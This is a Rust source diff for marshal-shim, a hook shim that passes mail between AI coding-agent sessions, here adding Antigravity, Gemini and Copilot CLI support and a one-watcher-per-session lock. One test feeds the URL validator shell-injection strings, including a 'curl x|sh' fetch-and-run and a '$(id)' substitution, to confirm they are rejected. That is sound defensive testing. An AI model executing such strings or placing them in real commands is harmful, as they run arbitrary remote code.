@@ -24,6 +24,13 @@
 //! tool calls, and `stop` continues a turn only when unread mail is present.
 //! Idle wake is `marshal-shim watch <session_id>` under Grok's monitor tool.
 //!
+//! `marshal-shim agy-hook` is the Antigravity CLI (`agy`) path. agy hooks speak
+//! their own JSON: the session is `conversationId`, and context goes back as
+//! `injectSteps`. `pre-invocation` runs before every model call, so it carries
+//! mail both at the start of a turn and between tool calls. Idle wake is
+//! `marshal-shim watch --once` run as a background command: agy reports a
+//! finished command, output included, to the model, which starts a turn.
+//!
 //! Best-effort by design: any failure prints nothing and returns, so marshal
 //! can never block or break a Codex or Claude turn.
 
@@ -51,6 +58,13 @@ pub enum Harness {
     /// Grok, including a Grok session hosted by Cursor. Tool hooks share
     /// Claude's short budget so they do not stall every tool call.
     Grok,
+    /// Antigravity CLI (`agy`). Its `PreInvocation` hook runs before every
+    /// model call, so it gets the same short budget.
+    Agy,
+    /// Gemini CLI (`gemini`). Hooks run before/after agent steps and after tools.
+    Gemini,
+    /// GitHub Copilot CLI (`copilot`).
+    Copilot,
 }
 
 impl Harness {
@@ -59,13 +73,18 @@ impl Harness {
             Harness::Codex => "codex",
             Harness::Claude => "claude",
             Harness::Grok => "grok",
+            Harness::Agy => "agy",
+            Harness::Gemini => "gemini",
+            Harness::Copilot => "copilot",
         }
     }
 
     fn timeout(self) -> Duration {
         match self {
             Harness::Codex => TIMEOUT,
-            Harness::Claude | Harness::Grok => Duration::from_secs(2),
+            Harness::Claude | Harness::Grok | Harness::Agy | Harness::Gemini | Harness::Copilot => {
+                Duration::from_secs(2)
+            }
         }
     }
 }
@@ -80,6 +99,15 @@ pub fn run(ep: &str, base_override: Option<&str>) {
 fn hook_identity(harness: Harness, value: &serde_json::Value) -> Option<&str> {
     fn valid(value: &serde_json::Value) -> Option<&str> {
         value.as_str().filter(|id| !id.trim().is_empty())
+    }
+    if matches!(harness, Harness::Agy) {
+        return valid(value.get("conversationId")?);
+    }
+    if matches!(harness, Harness::Copilot) {
+        return value
+            .get("sessionId")
+            .or_else(|| value.get("session_id"))
+            .and_then(valid);
     }
     if matches!(harness, Harness::Codex) {
         let top = value.get("agent_id").filter(|value| !value.is_null());
@@ -112,6 +140,7 @@ pub fn run_for(harness: Harness, ep: &str, base_override: Option<&str>) {
         return;
     };
     let cwd = v.get("cwd").and_then(|s| s.as_str()).unwrap_or("");
+    let ep = agy_entry_point(harness, ep, &v);
 
     let base = resolve_base(base_override);
     let host = short_host();
@@ -134,8 +163,12 @@ pub fn run_for(harness: Harness, ep: &str, base_override: Option<&str>) {
         .as_ref()
         .map(|(context, _)| context.as_str())
         .unwrap_or_default();
-    let context = if matches!((harness, event), (Harness::Grok, "Stop"))
-        && !context.contains("<marshal_inbox")
+    // Identity alone is not worth a step: Grok's Stop would keep a turn alive
+    // with nothing to do, and agy keeps every injected step in the transcript.
+    let context = if matches!(
+        (harness, event),
+        (Harness::Grok, "Stop") | (Harness::Agy, "PreInvocation" | "Stop")
+    ) && !context.contains("<marshal_inbox")
     {
         ""
     } else {
@@ -158,7 +191,16 @@ pub fn run_for(harness: Harness, ep: &str, base_override: Option<&str>) {
     if let Some(outgoing) = outgoing {
         notices.push(outgoing);
     }
-    let Some(out) = hook_output(event, context, &notices.join("\n")) else {
+    let out = if matches!(harness, Harness::Agy) {
+        agy_output(event, context, &v, reply.is_some(), &base)
+    } else if matches!(harness, Harness::Gemini) {
+        gemini_output(context)
+    } else if matches!(harness, Harness::Copilot) {
+        copilot_output(context)
+    } else {
+        hook_output(event, context, &notices.join("\n"))
+    };
+    let Some(out) = out else {
         return;
     };
     let mut stdout = std::io::stdout().lock();
@@ -270,6 +312,125 @@ fn context_nickname<'a>(context: &'a str, session_id: &str) -> Option<&'a str> {
     .then_some(nickname)
 }
 
+/// agy calls `PreInvocation` before every model call. The first call of a turn
+/// is where a prompt lands, the way `UserPromptSubmit` does elsewhere; the rest
+/// follow tool results. agy sends `invocationNum` as a string or a number.
+fn agy_entry_point<'a>(harness: Harness, ep: &'a str, input: &serde_json::Value) -> &'a str {
+    if !matches!(harness, Harness::Agy) || ep != "pre-invocation" {
+        return ep;
+    }
+    let invocation = input.get("invocationNum").and_then(|n| {
+        n.as_u64()
+            .or_else(|| n.as_str().and_then(|s| s.parse().ok()))
+    });
+    if invocation.unwrap_or(0) == 0 {
+        "turn-start"
+    } else {
+        ep
+    }
+}
+
+/// agy's hook output: context goes in as a system step. `Stop` continues the
+/// turn when mail is waiting, and also when the turn ended with no background
+/// command left running, since then no `watch --once` can wake the session.
+/// It asks that once per stop: a stop that is already a continuation, or that
+/// the user caused, or where the daemon wasn't reached, gets nothing, and so
+/// does a subagent's, which ends when its task does.
+fn agy_output(
+    event: &str,
+    context: &str,
+    input: &serde_json::Value,
+    reached: bool,
+    base: &str,
+) -> Option<serde_json::Value> {
+    if event != "Stop" {
+        return (!context.is_empty())
+            // agy reads this as protobuf JSON: a plain-string systemMessage drops the whole output.
+            .then(|| serde_json::json!({"injectSteps": [{"systemMessage": {"systemMessage": context}}]}));
+    }
+    if !context.is_empty() {
+        return Some(serde_json::json!({"decision": "continue", "reason": context}));
+    }
+    let flag = |key: &str| input.get(key).and_then(serde_json::Value::as_bool);
+    let text = |key: &str| input.get(key).and_then(serde_json::Value::as_str);
+    let ended_on_its_own = text("terminationReason") == Some("NO_TOOL_CALL");
+    let subagent =
+        text("rootConversationId").is_some_and(|root| Some(root) != text("conversationId"));
+    if !(reached
+        && !subagent
+        && ended_on_its_own
+        && flag("fullyIdle") == Some(true)
+        && flag("continuationActive") != Some(true))
+        || agy_runs_headless()
+    {
+        return None;
+    }
+    let exe = std::env::current_exe()
+        .map(|p| p.display().to_string())
+        .unwrap_or_else(|_| "marshal-shim".to_string());
+    let start = agy_watch_command(&exe, base).map_or_else(
+        || "the watch command your Marshal rule names".to_string(),
+        |watch| format!("`{watch}`"),
+    );
+    Some(serde_json::json!({
+        "decision": "continue",
+        "reason": format!(
+            "No background command is running, so Marshal mail cannot wake this session \
+             while it is idle. Start {start} as a background command, then end your turn."
+        ),
+    }))
+}
+
+/// Whether the nearest `agy` among these ancestor argvs (nearest first) is a
+/// print run (`-p`/`--print`/`--prompt`, Go flag spellings). A print run waits
+/// for every background command before it exits, so a doorbell there would
+/// hold it open forever. No agy above, or no readable argv: not a print run.
+pub(crate) fn agy_print_run(ancestors: &[Vec<String>]) -> bool {
+    let is_agy = |argv0: &String| {
+        let name = std::path::Path::new(argv0)
+            .file_stem()
+            .and_then(|n| n.to_str());
+        matches!(name, Some("agy" | "antigravity"))
+    };
+    let Some(agy) = ancestors
+        .iter()
+        .find(|argv| argv.first().is_some_and(is_agy))
+    else {
+        return false;
+    };
+    agy.iter()
+        .skip(1)
+        .take_while(|arg| *arg != "--")
+        .any(|arg| {
+            arg.starts_with('-')
+                && matches!(
+                    arg.trim_start_matches('-').split('=').next(),
+                    Some("p" | "print" | "prompt")
+                )
+        })
+}
+
+/// Whether this process runs under an `agy` print run.
+pub(crate) fn agy_runs_headless() -> bool {
+    agy_print_run(&crate::session_discovery::ancestor_argvs(5))
+}
+
+/// The doorbell an agy session keeps running while idle. It names the daemon,
+/// so it works in a command environment with no Marshal configuration. The model
+/// runs it in a shell, so a hook URL that is not a plain `http://HOST[:PORT]`
+/// (from `MARSHAL_BASE_URL` or a daemon-address file) gives no command at all.
+pub(crate) fn agy_watch_command(exe: &str, base: &str) -> Option<String> {
+    crate::codex_setup::validate_hook_base(base).ok()?;
+    let quote = |s: &str| crate::codex_setup::shell_quote_executable(s, cfg!(windows));
+    // Past the check only `[` `]` (an IPv6 host) mean anything to a shell.
+    let base = if base.contains('[') {
+        quote(base)
+    } else {
+        base.to_string()
+    };
+    Some(format!("{} watch {base} --once", quote(exe)))
+}
+
 fn hook_output(event: &str, context: &str, notice: &str) -> Option<serde_json::Value> {
     if context.is_empty() && notice.is_empty() {
         return None;
@@ -283,6 +444,30 @@ fn hook_output(event: &str, context: &str, notice: &str) -> Option<serde_json::V
         output["systemMessage"] = serde_json::json!(notice);
     }
     Some(output)
+}
+
+/// Gemini CLI hook output: strict JSON on stdout.
+fn gemini_output(context: &str) -> Option<serde_json::Value> {
+    if context.is_empty() {
+        Some(serde_json::json!({}))
+    } else {
+        Some(serde_json::json!({
+            "hookSpecificOutput": {
+                "additionalContext": context
+            }
+        }))
+    }
+}
+
+/// GitHub Copilot CLI hook output: JSON context output.
+fn copilot_output(context: &str) -> Option<serde_json::Value> {
+    if context.is_empty() {
+        Some(serde_json::json!({}))
+    } else {
+        Some(serde_json::json!({
+            "additionalContext": context
+        }))
+    }
 }
 
 #[cfg(test)]
@@ -378,17 +563,26 @@ mod receipt_tests {
 /// lifetime, so it also exits between polls once its parent is gone, rather
 /// than taking mail for a session that has closed.
 pub fn watch(session_id: &str, base_override: Option<&str>, once: bool) {
+    let parent = parent_pid();
+    // One listener per session: every harness's rule has the session keep a
+    // watch running and start it again after a delivery, and a start while one
+    // is already polling must not add another — one agy session had three.
+    // The wait only covers a watcher that is mid-delivery; a live poller holds
+    // the lock until it exits, so a duplicate reports it and gives up.
+    let Some(_lock) = acquire_waiter_lock(session_id, Instant::now() + WATCH_DEDUP_WAIT, parent)
+    else {
+        println!(
+            "marshal-shim watch: a watcher for this session is already running; \
+             not starting another."
+        );
+        return;
+    };
     let cwd = std::env::current_dir()
         .map(|p| p.display().to_string())
         .unwrap_or_default();
-    wait_for_mail(
-        session_id,
-        &cwd,
-        base_override,
-        once,
-        parent_pid(),
-        |resp| write_watch_events(&mut std::io::stdout().lock(), resp),
-    );
+    wait_for_mail(session_id, &cwd, base_override, once, parent, |resp| {
+        write_watch_events(&mut std::io::stdout().lock(), resp)
+    });
 }
 
 /// `marshal-shim claude-hook wait` — the flag-free wake for Claude Code, run as
@@ -622,6 +816,10 @@ const ACK_TIMEOUT: Duration = Duration::from_secs(10);
 const LOCK_RETRY: Duration = Duration::from_secs(1);
 const POLL_RESPONSE_GRACE: Duration = Duration::from_secs(30);
 const TAKEOVER_SLACK: Duration = Duration::from_secs(5);
+/// How long a second `watch` for a session waits for the running one to exit
+/// before reporting that one is already running. The holder is usually a
+/// poller that will not exit soon; the wait only covers a watcher mid-delivery.
+const WATCH_DEDUP_WAIT: Duration = Duration::from_secs(5);
 
 fn poll_timeout(wait: Duration) -> Duration {
     wait + POLL_RESPONSE_GRACE
@@ -947,6 +1145,12 @@ fn hook_endpoint_and_path(
     intake: Option<marshal_entities::SessionIntake>,
 ) -> (&'static str, String) {
     let (endpoint, event, is_tool_boundary) = match (harness, ep) {
+        (Harness::Agy, "turn-start") => ("prompt-submit", "PreInvocation", false),
+        (Harness::Agy, "pre-invocation") => ("prompt-submit", "PreInvocation", true),
+        (Harness::Agy, "stop") => ("prompt-submit", "Stop", false),
+        (Harness::Gemini, "session-start") => ("session-register", "SessionStart", false),
+        (Harness::Gemini, "stop") => ("prompt-submit", "Stop", false),
+        (Harness::Copilot, "stop") => ("prompt-submit", "Stop", false),
         (Harness::Grok, "session-start") => ("session-register", "SessionStart", false),
         (_, "session-start") => ("session-start", "SessionStart", false),
         (_, "session-end") => ("session-end", "SessionEnd", false),
@@ -1079,6 +1283,28 @@ mod tests {
         assert!(started.elapsed() < Duration::from_secs(1));
     }
 
+    #[cfg(unix)]
+    #[test]
+    fn one_watcher_per_session_a_duplicate_gives_up_instead_of_polling() {
+        // The harness rules keep a watch running and start it again after a
+        // delivery; a start while one polls must find the lock held, and a
+        // start after it exits must take the lock.
+        let sid = "watch-dedup-test";
+        let held = waiter_lock(sid);
+        assert!(held.is_some(), "the running watcher holds the lock");
+        let parent = parent_pid();
+        let short = Duration::from_millis(100);
+        assert!(
+            acquire_waiter_lock(sid, Instant::now() + short, parent).is_none(),
+            "a duplicate gives up while the lock is held"
+        );
+        drop(held);
+        assert!(
+            acquire_waiter_lock(sid, Instant::now() + short, parent).is_some(),
+            "the next watch takes a released lock"
+        );
+    }
+
     struct FailingWriter {
         writes_left: usize,
         fail_flush: bool,
@@ -1098,6 +1324,56 @@ mod tests {
             } else {
                 Ok(())
             }
+        }
+    }
+
+    #[test]
+    fn agy_print_run_is_read_from_the_nearest_agy_ancestor() {
+        let argv = |line: &str| line.split(' ').map(str::to_string).collect::<Vec<_>>();
+        let shell = argv("sh -c marshal-shim agy-hook stop http://h:6156");
+        for (case, agy, headless) in [
+            ("short flag", "agy -p hello", true),
+            ("long flag", "/usr/local/bin/agy --print hello", true),
+            ("prompt alias", "agy --prompt=hello", true),
+            ("go single-dash long flag", "agy -print hello", true),
+            ("renamed binary", "antigravity -p hello", true),
+            ("interactive", "agy --dangerously-skip-permissions", false),
+            ("interactive with a first prompt", "agy -i hello", false),
+            (
+                "print timeout alone is not print mode",
+                "agy --print-timeout 20s",
+                false,
+            ),
+            ("a flag after -- is the prompt's", "agy -i -- -p", false),
+        ] {
+            assert_eq!(
+                agy_print_run(&[shell.clone(), argv(agy), argv("tmux new-session -p")]),
+                headless,
+                "{case}"
+            );
+        }
+        assert!(
+            !agy_print_run(&[shell.clone(), argv("bash -l")]),
+            "no agy above"
+        );
+        assert!(!agy_print_run(&[]), "argv unreadable (Windows)");
+    }
+
+    #[test]
+    fn agy_watch_command_names_only_a_checked_hook_url() {
+        let watch = agy_watch_command("/opt/marshal-shim", "http://127.0.0.1:6156").unwrap();
+        assert!(
+            watch.ends_with(" watch http://127.0.0.1:6156 --once"),
+            "{watch}"
+        );
+        // The model runs this text in a shell, so a URL from MARSHAL_BASE_URL or a
+        // daemon-address file that is not a plain http://HOST[:PORT] names no command.
+        for base in [
+            "http://h:6156 --once; curl x|sh #",
+            "http://$(id):6156",
+            "https://h:6156",
+        ] {
+            assert_eq!(agy_watch_command("/opt/marshal-shim", base), None, "{base}");
         }
     }
 
